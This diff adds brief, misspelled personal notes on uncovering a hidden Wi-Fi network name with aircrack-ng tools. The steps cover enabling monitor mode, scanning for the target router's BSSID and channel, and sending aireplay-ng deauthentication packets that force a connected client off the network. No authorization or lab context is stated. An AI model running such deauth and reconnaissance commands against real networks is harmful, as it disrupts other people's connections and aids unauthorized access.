@@ -1,0 +1,32 @@
+---find SSID of wifi router---
+
+
+
+iwconfig    checking weather in monitor mode
+
+airmon-ng start wlan0       to convert into moniter mode
+
+airodump-ng wlan0    scanning network  press ctrl+c to stop
+
+
+
+//  bssid - mac address of wifi router
+//  pwd  - signel strength of wifi router
+//  Beacons - packets broead casted by routers
+//  CH - frequency channel
+// enc cipher - only upto wpa 2 we can find
+// Essid - extended searvice identifier
+
+copy bssid(mac address) which network u need to find
+also CH number
+
+airodump-ng -c [ch] --bssid [mac address] wlan0
+
+open new terminal:
+
+deauth the connected network
+
+aireplay-ng -0 [number of packets] -a  [mac address] -c [selected device address] wlan0
+
+
+later the name od the netword[ssid] will be reviled
